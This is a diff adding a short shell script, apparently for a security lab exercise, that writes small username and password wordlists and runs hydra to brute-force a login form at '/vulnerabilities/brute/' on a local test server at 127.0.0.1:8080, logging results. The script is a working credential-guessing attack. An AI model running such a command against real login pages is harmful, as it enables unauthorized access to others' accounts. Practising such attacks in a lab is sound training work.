@@ -1,0 +1,20 @@
+mkdir -p ~/lab2_evidence
+
+cat > ~/lab2_evidence/userlist.txt <<'EOF'
+admin
+smithy
+user1
+user2
+EOF
+
+cat > ~/lab2_evidence/passlist.txt <<'EOF'
+password
+12345
+asdfg
+pilloylillo
+EOF
+
+
+hydra -L ~/lab2_evidence/userlist.txt -P ~/lab2_evidence/passlist.txt 127.0.0.1 -s 8080 \
+  http-form-post '/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:F=Username and/or password incorrect.' \
+  -t 1 -o ~/lab2_evidence/hydra_results.txt
